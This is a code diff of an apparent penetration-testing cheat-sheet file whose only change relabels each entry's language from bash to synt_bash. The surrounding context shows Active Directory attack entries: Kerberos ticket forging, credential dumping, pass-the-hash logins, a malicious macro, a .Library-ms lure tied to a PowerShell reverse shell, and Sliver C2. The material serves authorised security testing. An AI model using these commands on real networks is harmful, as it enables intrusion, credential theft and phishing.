@@ -5,7 +5,7 @@ usefullCommandList["ad_techniques"] = [
             {
                 "title": "Resource-based Constrained Delegation (RBCD) impacket",
                 "explanation": "Use 'impacket' to perform Resource-based Constrained Delegation (RBCD) attack in Active Directory.",
-                "language": bash,
+                "language": synt_bash,
                 "command": "rbcd # resource-based constrained delegation attack",
                 "command_variation": `##### REQUIREMENTS:
 - "Generic all" permission on the target object (e.g. computer account)
@@ -36,7 +36,7 @@ secretsdump.py {{DOMAIN}}.{{ROOTDNS}}/administrator@{{HOSTNAME}}.{{DOMAIN}}.{{RO
             {
                 "title": "owns permissions",
                 "explanation": "Use 'dacledit.py' and 'net rpc' to exploit 'owns' permissions in Active Directory.",
-                "language": bash,
+                "language": synt_bash,
                 "command": "dacledit/ net rpc # 'owns' permissions attack",
                 "command_variation": `##### REQUIREMENTS:
 - "Owns" permissions on the target object (e.g. target group)
@@ -57,7 +57,7 @@ net rpc group addmem "<GROUP>" "{{USERNAME}}" -U '{{DOMAIN}}.{{ROOTDNS}}'/'{{USE
             {
                 "title": "GenericAll permissions # shadow credentials",
                 "explanation": "Use 'pywhisker' to exploit 'Genericall' permissions in Active Directory.",
-                "language": bash,
+                "language": synt_bash,
                 "command": "pywhisker / certipy # shadowcredentials attack (GenericAll permissions)",
                 "command_variation": `##### REQUIREMENTS:
 - "GenericAll" permissions on the target object (e.g. target group)
@@ -96,7 +96,7 @@ getnthash.py -key <aes-hash> {{DOMAIN}}.{{ROOTDNS}}/<targetAccount>
             {
                 "title": "Silver ticket attack",
                 "explanation": "Use 'ticketer.py' to retrieve a silver ticket as the 'service administrator user'",
-                "language": bash,
+                "language": synt_bash,
                 "command": "# silver ticket attack",
                 "command_variation": `##### REQUIREMENTS:
 - SPN password hash of the service account
@@ -187,7 +187,7 @@ ticketer.py -nthash 4d28cf5252d39971419580a51484ca09 -domain-sid S-1-5-21-198737
             {
                 "title": "Golden ticket attack",
                 "explanation": "Use 'ticketer.py' to generate a golden ticket for unrestricted access to the entire Active Directory domain.",
-                "language": bash,
+                "language": synt_bash,
                 "command": "# Golden ticket attack",
                 "command_variation": `##### REQUIREMENTS:
 # - password hash of the krbtgt account
@@ -219,7 +219,7 @@ psexec.py -k '{{HOSTNAME}}'.'{{DOMAIN}}'.'{{ROOTDNS}}' -dc-ip {{RHOST}}
             {
                 "title": "Golden ticket attack - RODC",
                 "explanation": "Use multiple tools to generate a golden ticket for a RODC, and retrieve the administrator hash",
-                "language": bash,
+                "language": synt_bash,
                 "command": "# Golden ticket attack - RODC",
                 "command_variation": `##### REQUIREMENTS:
 # - Administrative access to the RODC
@@ -277,7 +277,7 @@ evil-winrm -i {{RHOST}} -u {{USERNAME}} -H {{HASH}}
             {
                 "title": "PTT (pass the ticket attack)",
                 "explanation": "use PTT (pass the ticket) to authenticate with a forged Kerberos ticket in an Active Directory environment.",
-                "language": bash,
+                "language": synt_bash,
                 "command": "# pass the ticket attack",
                 "command_variation": `##### REQUIREMENTS:
 # - Access to TGT or TGS ticket in .kirbi or .ccache format
@@ -325,7 +325,7 @@ smbclient.py -k -no-pass '{{HOSTNAME}}'.'{{DOMAIN}}'.'{{ROOTDNS}}'
             {
                 "title": "Ticket attacks (certipy)",
                 "explanation": "Use 'certipy' to scan for and exploit vulnerable Active Directory Certificate Services (AD CS) - ESC1, ESC7, ESC16, ESC17",
-                "language": bash,
+                "language": synt_bash,
                 "command": "certipy # ESC, ticket attacks (ESC1, ESC7, ESC16, ESC17)",
                 "command_variation": ``,
                 "command_list": [
@@ -517,7 +517,7 @@ evil-winrm -i {{HOSTNAME}}.{{DOMAIN}}.{{ROOTDNS}} -u tempUserG -p DiffPword951
             {
                 "title": "ExtraSids attack (RaiseChild/ SidHistory)",
                 "explanation": "Obtain Domain Admin on Domain A via Domain B",
-                "language": bash,
+                "language": synt_bash,
                 "command": "ExtraSids # also known as: raisechild, sidhistory",
                 "command_variation": ``,
                 "command_list": [
@@ -621,7 +621,7 @@ d-----        \t9/15/2018  \t12:19 AM               \tPerfLogs
             {
                 "title": "Read .vhd/ .vhdx SAM hashes",
                 "explanation": "",
-                "language": bash,
+                "language": synt_bash,
                 "command": "vhd/ vhdx extraction # read SAM hashes from .vhd or .vhdx file",
                 "command_variation": `##### REQUIREMENTS:
 # you can reach a .vhd or .vhdx file on a remote share (SMB) or locally
@@ -660,7 +660,7 @@ secretsdump.py -sam SAM -system SYSTEM LOCAL
             {
                 "title": "Malicious macro file (.doc)",
                 "explanation": "Generate a malicious macro file",
-                "language": bash,
+                "language": synt_bash,
                 "command": "Malicious macro file (.doc)",
                 "command_variation": `##### REQUIREMENTS:
 # Software that can generate a .doc file with macros, e.g. Microsoft Word or LibreOffice
@@ -777,7 +777,7 @@ End Sub
             {
                 "title": "Malicious windows lib (.Library-ms)",
                 "explanation": "Generate a malicious windows .Library-ms and .lnk file to achieve code execution",
-                "language": bash,
+                "language": synt_bash,
                 "command": "Malicious windows lib (.Library-ms)",
                 "command_variation": `##### REQUIREMENTS:
 # 1. 'config.Library-ms', 'automatic_config.lnk' and 'Invoke-PowerShellTcp.ps1' served on a webdav share
@@ -843,7 +843,7 @@ swaks --to RECIEVER@example.com --from SENDER@example.com -ap --attach @config.L
             {
                 "title": "SPN Hijacking",
                 "explanation": "Hijack SPNs to impersonate a privileged user and obtain a service ticket for a high-value target in the domain.",
-                "language": bash,
+                "language": synt_bash,
                 "command": "SPN hijacking",
                 "command_variation": `##### REQUIREMENTS:
 # 1. Write access to SPNs on both the source and target computer/user accounts
@@ -915,7 +915,7 @@ impacket-getST -spn 'HTTP/WEB01.pirate.htb' -impersonate "administrator" 'pirate
             {
                 "title": "Utilizing 'sliver' C2 framework",
                 "explanation": "Use the 'sliver' C2 framework to setup listeners/beacons, execute commands, port forward, enumerate the domain and attack credentials",
-                "language": bash,
+                "language": synt_bash,
                 "command": "sliver C2 # startup, commands, port forwarding, beacons, armory, domain enumeration, credentials",
                 "command_variation": ``,
                 "command_list": [
